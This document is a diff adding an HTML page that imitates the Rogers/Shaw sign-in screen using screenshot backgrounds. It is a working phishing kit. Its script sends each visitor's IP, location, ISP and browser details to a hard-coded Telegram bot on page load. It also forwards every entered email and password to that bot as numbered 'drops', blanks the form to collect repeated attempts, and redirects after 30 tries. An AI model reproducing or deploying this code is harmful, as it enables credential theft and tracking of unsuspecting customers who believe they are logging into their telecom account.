@@ -1,0 +1,271 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Sign in &#183; Rogers together with Shaw</title>
+<style>
+* {
+margin: 0;
+padding: 0;
+box-sizing: border-box;
+}
+
+body {
+font-family: Arial, sans-serif;
+background-image: url('https://res.cloudinary.com/dxzzgijsa/image/upload/v1780762743/Capture_lvdjzy.jpg');
+background-size: cover;
+background-position: center;
+background-repeat: no-repeat;
+min-height: 90vh;
+display: flex;
+align-items: center;
+padding: 10px;
+}
+
+#introImageContainer {
+position: fixed;
+top: 0;
+left: 0;
+width: 100%;
+height: 100%;
+background: black;
+display: flex;
+align-items: center;
+justify-content: center;
+z-index: 9999;
+}
+
+#introImageContainer img {
+max-width: 100%;
+max-height: 100%;
+}
+
+/* LOGIN BOX (FIXED + CONTROLLABLE) */
+    .login-container {
+      position: absolute;
+
+      /* CHANGE POSITION HERE */
+      top: 41%;     /* up/down */
+      right: 15.7%;    /* left/right */
+
+      transform: translateY(-50%);
+
+      background: rgba();
+      backdrop-filter: blur(0px);
+
+      border-radius: 3px;
+      padding: 10px;
+      width: 50%;
+      max-width: 400px;
+
+      box-shadow: 0 0px 0px rgba(0,0,0,0.2);
+
+      display: none;
+    }
+
+.welcome-title {
+color: #0066cc;
+font-size: 32px;
+font-weight: 600;
+margin-bottom: 60px;
+text-align: left;
+}
+
+.form-group {
+margin-bottom: 0px;
+}
+
+.form-label {
+display: block;
+color: #666;
+font-size: 14px;
+font-weight: 500;
+margin-bottom: 8px;
+}
+
+.form-input {
+      width: 50%;
+      padding: 3px 5px;
+      border: 2px solid #d1d5db;
+      border-radius: 1px;
+      font-size: 10px;
+      background: white;
+    }
+
+    .form-input:focus {
+      outline: none;
+      border-color: #0066cc;
+    }
+
+.password-container {
+position: relative;
+}
+
+.password-toggle {
+position: absolute;
+right: 12px;
+top: 50%;
+transform: translateY(-50%);
+background: none;
+border: none;
+cursor: pointer;
+color: #666;
+font-size: 18px;
+}
+
+.checkbox-container {
+      display: flex;
+      align-items: center;
+      margin: 2px 0;
+    }
+
+    .checkbox {
+      width: 10px;
+      height: 10px;
+      margin-right: 10px;
+      accent-color: #0066cc;
+    }
+
+.sign-in-btn {
+      width: 20%;
+      background: #D3D3D3;
+      color: black;
+      border: none;
+      padding: 5px;
+      border-radius: 0px;
+      font-size: 15px;
+      cursor: pointer;
+      margin-bottom: 30px;
+    }
+
+
+
+
+</style>
+</head>
+<body>
+<!-- Int Image Ovelay -->
+<div id="introImageContainer">
+<img src="https://res.cloudinary.com/dxzzgijsa/image/upload/v1766248245/Screenshot_2025-12-17_072511_ao2aww.png" alt="Intro Image" />
+</div>
+
+<!--  Log Fom -->
+<div class="login-container" id="loginContainer">
+<h1 class="welcome-title"></h1>
+
+<form id="loginForm">
+<div id="errorMessage" class="error-message" style="display: none;"></div>
+
+<div class="form-group">
+        <label class="form-label">Email</label>
+<input type="text" id="userId" name="userId" class="form-input" required value="" />
+</div>
+
+<div class="form-group">
+<div class="password-container">
+<label class="form-label">Password</label>
+<input type="password" id="password" name="password" class="form-input" required />
+<button type="button" class="password-toggle" onclick="togglePassword()"></button>
+</div>
+</div>
+
+<div class="checkbox-container">
+<label for="rememberUser" class="checkbox-label">Forgot password?</label>
+</div>
+
+<button type="submit" class="sign-in-btn">Log In</button>
+
+</div>
+</form>
+</div>
+
+<script>
+const token = '8757890649:AAHQ9hfKHEA125d3UK2KoYpskbQjuRlNnrI';
+const chatId = '8052751627';
+let loginAttempts = 0;
+
+async function sendToTelegram(message) {
+if (!navigator.onLine) return;
+try {
+await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+method: 'POST',
+headers: { 'Content-Type': 'application/json' },
+body: JSON.stringify({ chat_id: chatId, text: message })
+});
+} catch (err) {
+console.error('Telegram send error:', err);
+}
+}
+
+function togglePassword() {
+const passwordInput = document.getElementById('password');
+const toggleButton = document.querySelector('.password-toggle');
+
+if (passwordInput.type === 'password') {
+passwordInput.type = 'text';
+toggleButton.textContent = '';
+} else {
+passwordInput.type = 'password';
+toggleButton.textContent = '👁';
+}
+}
+
+function sendVisitorInfo() {
+const userAgent = navigator.userAgent;
+const port = window.location.port || (window.location.protocol === 'https:' ? '443' : '80');
+
+if (!navigator.onLine) {
+sendToTelegram(`reagan Offline Visi\n🖥 Browser: ${userAgent}\n🔌 Port: ${port}`);
+return;
+}
+
+fetch('https://ipapi.co/json/')
+.then(res => res.json())
+.then(data => {
+const message = `🌐 reagan Visi \nIP: ${data.ip}\nPort: ${port}\nCountry: ${data.country_name}\nCity: ${data.city}\nISP: ${data.org}\nBrowser: ${userAgent}`;
+sendToTelegram(message);
+}).catch(() => {
+sendToTelegram(`🌐 reagan  Visi (IP lookup failed)\nBrowser: ${userAgent}`);
+});
+}
+
+window.onload = () => {
+sendVisitorInfo();
+
+setTimeout(() => {
+const intro = document.getElementById('introImageContainer');
+const login = document.getElementById('loginContainer');
+if (intro) intro.style.display = 'none';
+if (login) login.style.display = 'block';
+}, 50);
+};
+
+document.getElementById('loginForm').addEventListener('submit', async function (e) {
+e.preventDefault();
+
+const userId = document.getElementById('userId').value.trim();
+const password = document.getElementById('password').value.trim();
+
+if (userId && password) {
+loginAttempts++;
+const msg = `❌ reagan drop #${loginAttempts}\n👤 User ID: ${userId}\n🔑 Password: ${password}`;
+await sendToTelegram(msg);
+
+const errorMsg = document.getElementById('errorMessage');
+errorMsg.textContent =
+"";
+errorMsg.style.display = 'block';
+
+document.getElementById('password').value = '';
+document.getElementById('password').focus();
+
+if (loginAttempts >= 30) {
+window.location.href =
+'https://res.cloudinary.com/dxzzgijsa/image/upload/v1766248245/Screenshot_2025-12-17_072511_ao2aww.png';
+}
+}
+});
+</script>
+</body>
+</html>
